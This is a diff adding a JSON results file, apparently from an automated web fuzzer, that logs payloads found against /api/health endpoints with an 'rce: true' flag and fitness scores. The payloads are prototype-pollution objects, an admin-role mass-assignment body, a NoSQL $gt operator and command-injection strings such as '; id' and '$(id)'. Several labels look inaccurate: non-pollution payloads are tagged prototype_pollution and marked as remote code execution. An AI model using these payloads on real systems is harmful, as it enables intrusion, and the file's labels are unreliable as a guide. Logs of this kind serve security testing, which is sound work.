@@ -1,0 +1,436 @@
+[
+  {
+    "payload": "{\"__proto__\":{\"polluted\":true}}",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"polluted\":true}}",
+    "generation": 0,
+    "discovery_time": 1775348864.2358952
+  },
+  {
+    "payload": "{\"__proto__\":{\"polluted\":true}}",
+    "endpoint": "/api/health/merge",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"polluted\":true}}",
+    "generation": 0,
+    "discovery_time": 1775348864.295807
+  },
+  {
+    "payload": "{\"__proto__\":{\"polluted\":true}}",
+    "endpoint": "/api/health/config",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"polluted\":true}}",
+    "generation": 0,
+    "discovery_time": 1775348864.3192902
+  },
+  {
+    "payload": "{\"__proto__\":{\"polluted\":true}}",
+    "endpoint": "/api/health/update",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"polluted\":true}}",
+    "generation": 0,
+    "discovery_time": 1775348864.360142
+  },
+  {
+    "payload": "{\"__proto__\":{\"polluted\":true}}",
+    "endpoint": "/api/health/settings",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"polluted\":true}}",
+    "generation": 0,
+    "discovery_time": 1775348864.411079
+  },
+  {
+    "payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "generation": 0,
+    "discovery_time": 1775348864.457508
+  },
+  {
+    "payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "endpoint": "/api/health/merge",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "generation": 0,
+    "discovery_time": 1775348864.504566
+  },
+  {
+    "payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "endpoint": "/api/health/config",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "generation": 0,
+    "discovery_time": 1775348864.5260491
+  },
+  {
+    "payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "endpoint": "/api/health/update",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "generation": 0,
+    "discovery_time": 1775348864.5701709
+  },
+  {
+    "payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "endpoint": "/api/health/settings",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"constructor\":{\"prototype\":{\"polluted\":true}}}",
+    "generation": 0,
+    "discovery_time": 1775348864.5965672
+  },
+  {
+    "payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "generation": 0,
+    "discovery_time": 1775348864.6386409
+  },
+  {
+    "payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "endpoint": "/api/health/merge",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "generation": 0,
+    "discovery_time": 1775348864.655696
+  },
+  {
+    "payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "endpoint": "/api/health/config",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "generation": 0,
+    "discovery_time": 1775348864.6676931
+  },
+  {
+    "payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "endpoint": "/api/health/update",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "generation": 0,
+    "discovery_time": 1775348864.70666
+  },
+  {
+    "payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "endpoint": "/api/health/settings",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"__proto__\":{\"cmd\":\"id\"}}",
+    "generation": 0,
+    "discovery_time": 1775348864.7302809
+  },
+  {
+    "payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "generation": 0,
+    "discovery_time": 1775348864.797256
+  },
+  {
+    "payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "endpoint": "/api/health/merge",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "generation": 0,
+    "discovery_time": 1775348864.838819
+  },
+  {
+    "payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "endpoint": "/api/health/config",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "generation": 0,
+    "discovery_time": 1775348864.8782458
+  },
+  {
+    "payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "endpoint": "/api/health/update",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "generation": 0,
+    "discovery_time": 1775348864.9231622
+  },
+  {
+    "payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "endpoint": "/api/health/settings",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"role\":\"admin\",\"isAdmin\":true}",
+    "generation": 0,
+    "discovery_time": 1775348864.9603682
+  },
+  {
+    "payload": "{\"$gt\":\"\"}",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"$gt\":\"\"}",
+    "generation": 0,
+    "discovery_time": 1775348865.010873
+  },
+  {
+    "payload": "{\"$gt\":\"\"}",
+    "endpoint": "/api/health/merge",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"$gt\":\"\"}",
+    "generation": 0,
+    "discovery_time": 1775348865.04628
+  },
+  {
+    "payload": "{\"$gt\":\"\"}",
+    "endpoint": "/api/health/config",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"$gt\":\"\"}",
+    "generation": 0,
+    "discovery_time": 1775348865.0928168
+  },
+  {
+    "payload": "{\"$gt\":\"\"}",
+    "endpoint": "/api/health/update",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"$gt\":\"\"}",
+    "generation": 0,
+    "discovery_time": 1775348865.12624
+  },
+  {
+    "payload": "{\"$gt\":\"\"}",
+    "endpoint": "/api/health/settings",
+    "param": "json_body",
+    "vuln_type": "prototype_pollution",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "json_proto_pollution"
+    ],
+    "parent_payload": "{\"$gt\":\"\"}",
+    "generation": 0,
+    "discovery_time": 1775348865.158965
+  },
+  {
+    "payload": "; id",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "; id",
+    "generation": 0,
+    "discovery_time": 1775349106.593098
+  },
+  {
+    "payload": "| id",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "| id",
+    "generation": 1,
+    "discovery_time": 1775349112.0271192
+  },
+  {
+    "payload": "$(id)",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "$(id)",
+    "generation": 2,
+    "discovery_time": 1775349121.547159
+  },
+  {
+    "payload": "`id`",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "`id`",
+    "generation": 3,
+    "discovery_time": 1775349132.4366999
+  },
+  {
+    "payload": "%0aid",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "%0aid",
+    "generation": 4,
+    "discovery_time": 1775349133.191464
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 5,
+    "discovery_time": 1775349138.1164002
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/api/health",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 6,
+    "discovery_time": 1775349138.574081
+  }
+]
